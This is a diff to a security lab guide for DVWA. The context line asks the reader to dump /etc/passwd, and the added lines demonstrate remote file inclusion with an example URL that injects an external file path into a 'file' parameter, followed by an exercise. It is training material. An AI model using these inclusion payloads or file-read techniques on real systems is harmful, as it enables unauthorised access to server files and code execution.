@@ -143,6 +143,14 @@ Can you find a way to be able to dump the /etc/passwd file?
 <img width="1154" alt="Untitled 11" src="https://github.com/FastlySE/FastlyForwardLab/assets/113071464/83f86e1f-d781-49c9-b9aa-3195ad3e5ffd">   
 
 
+If the vulnerable application accepts protocols, then it’s also possible to include files and scripts located on external website:  
+http://example.com/index.php?file=http://www.owasp.org/malicioustxt    
+
+
+
+**Exercise:** Try this out on the DVWA app - use this technique to grab the contents of `http://www.msftconnecttest.com/connecttest.txt` in the **File Inclusion** lab section.    
+
+
 # Terraform Deployment
 ## Documentation
 
